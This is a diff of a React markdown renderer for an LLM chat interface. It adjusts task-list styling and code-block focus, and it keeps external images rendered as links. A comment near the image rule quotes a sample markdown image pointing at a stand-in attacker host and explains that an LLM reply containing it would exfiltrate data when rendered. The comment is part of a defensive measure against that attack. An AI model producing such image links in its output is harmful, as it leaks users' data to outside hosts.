@@ -72,9 +72,13 @@ const MARKDOWN_COMPONENTS: ComponentProps<typeof ReactMarkdownGfm>['components']
     h5: ({ node, ...props }) => <h5 className="mt-2.5 mb-1 text-sm font-semibold text-slate-200 first:mt-0" {...props} />,
     h6: ({ node, ...props }) => <h6 className="mt-2.5 mb-1 text-xs font-semibold uppercase tracking-wide text-slate-400 first:mt-0" {...props} />,
     p: ({ node, ...props }) => <p className="my-2 leading-6 first:mt-0 last:mb-0" {...props} />,
-    ul: ({ node, ...props }) => <ul className="my-2 list-disc space-y-1 pl-5 leading-6 marker:text-indigo-400 first:mt-0 last:mb-0" {...props} />,
-    ol: ({ node, ...props }) => <ol className="my-2 list-decimal space-y-1 pl-5 leading-6 marker:font-semibold marker:text-indigo-300 first:mt-0 last:mb-0" {...props} />,
-    li: ({ node, ...props }) => <li className="text-slate-200 [&>p]:my-1 [&>ul]:my-1 [&>ol]:my-1" {...props} />,
+    ul: ({ node, className, ...props }) => <ul className={`my-2 list-disc space-y-1 pl-5 leading-6 marker:text-indigo-400 first:mt-0 last:mb-0 ${className ?? ''}`} {...props} />,
+    ol: ({ node, className, ...props }) => <ol className={`my-2 list-decimal space-y-1 pl-5 leading-6 marker:font-semibold marker:text-indigo-300 first:mt-0 last:mb-0 ${className ?? ''}`} {...props} />,
+    // GFM añade su propia clase; conservarla sin perder los estilos del chat.
+    li: ({ node: _node, className, ...props }) => {
+        const isTask = className?.split(/\s+/).includes('task-list-item');
+        return <li className={`text-slate-200 [&>p]:my-1 [&>ul]:my-1 [&>ol]:my-1 ${isTask ? 'list-none' : ''} ${className ?? ''}`} {...props} />;
+    },
     // Sin pastilla de fondo: cada negrita llevaba bg + padding y una respuesta
     // con muchas cifras parecía un mosaico; la negrita limpia jerarquiza igual.
     strong: ({ node, ...props }) => <strong className="font-semibold text-white" {...props} />,
@@ -87,11 +91,11 @@ const MARKDOWN_COMPONENTS: ComponentProps<typeof ReactMarkdownGfm>['components']
         <code className={`rounded bg-slate-800 px-1 py-0.5 font-mono text-[0.85em] text-slate-100 ${className ?? ''}`} {...props} />
     ),
     pre: ({ node, ...props }) => (
-        <pre className="my-2 max-w-full overflow-x-auto rounded-lg bg-slate-950/70 p-3 text-xs leading-5 first:mt-0 last:mb-0 [&_code]:bg-transparent [&_code]:p-0" {...props} />
+        <pre tabIndex={0} className="my-2 max-w-full overflow-x-auto rounded-lg bg-slate-950/70 p-3 text-xs leading-5 first:mt-0 last:mb-0 focus-visible:outline focus-visible:outline-2 focus-visible:outline-indigo-400 [&_code]:bg-transparent [&_code]:p-0" {...props} />
     ),
     // Imagen externa = enlace, nunca <img> automático: un markdown del LLM
     // con ![x](https://atacante/?datos) exfiltraría al pintar (MarkdownImage).
-    img: ({ node, src, alt, title }) => (
+    img: ({ src, alt, title }) => (
         <MarkdownImage src={typeof src === 'string' ? src : undefined} alt={alt} title={title} />
     ),
     // w-max min-w-full: la tabla mide su ANCHO INTRINSECO (con w-full se
